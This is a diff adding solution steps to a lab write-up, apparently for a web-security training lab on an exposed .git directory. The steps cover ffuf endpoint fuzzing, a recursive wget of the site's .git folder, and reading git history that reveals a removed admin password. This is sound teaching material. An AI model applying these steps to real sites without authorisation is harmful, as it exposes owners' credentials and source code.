@@ -84,7 +84,7 @@ You can log in to your own account using the following credentials: `wiener:pete
 
 - Solution
 
-    1. Use `ffuf` to discover endpoints. `.git` has to be investigated further.
+    1. Use `SecLists/Discovery/Web-Content/dsstorewordlist.txt` wordlist, to discover endpoints.
     ```
     ffuf -u "https://uuid.web-security-academy.net/FUZZ" -w SecLists/Discovery/Web-Content/dsstorewordlist.txt -c
     ...
@@ -94,6 +94,37 @@ You can log in to your own account using the following credentials: `wiener:pete
     analytics               [Status: 200, Size: 0, Words: 1, Lines: 1, Duration: 71ms]
     logout                  [Status: 302, Size: 0, Words: 1, Lines: 1, Duration: 108ms]
     ```
-    2. 
+    2. Download the version control history of the website.
+    ```
+    wget -r "https://uuid.web-security-academy.net/.git"
+    ```
+    3. Change into the `.git` directory and do a `git log`.
+    ```
+    commit b3c75939ffb61480adac0253742b29af73bb9492 (HEAD -> master)
+    Author: Carlos Montoya <carlos@carlos-montoya.net>
+    Date:   Tue Jun 23 14:05:07 2020 +0000
+
+        Remove admin password from config
+
+    commit 9ef3a538bab5e38d702bab0a8fa411a34fc60b0a
+    Author: Carlos Montoya <carlos@carlos-montoya.net>
+    Date:   Mon Jun 22 16:23:42 2020 +0000
+
+    Add skeleton admin panel
+    ```
+    4. Notice, there is an admin password in the *config*. `git status` reveals the files.
+    ```
+    On branch master
+    Changes not staged for commit:
+      (use "git add/rm <file>..." to update what will be committed)
+      (use "git restore <file>..." to discard changes in working directory)
+            deleted:    admin.conf
+            deleted:    admin_panel.php
+
+    no changes added to commit (use "git add" and/or "git commit -a")
+    ```
+
+>NOTE:<br>
+>
 
 </details>
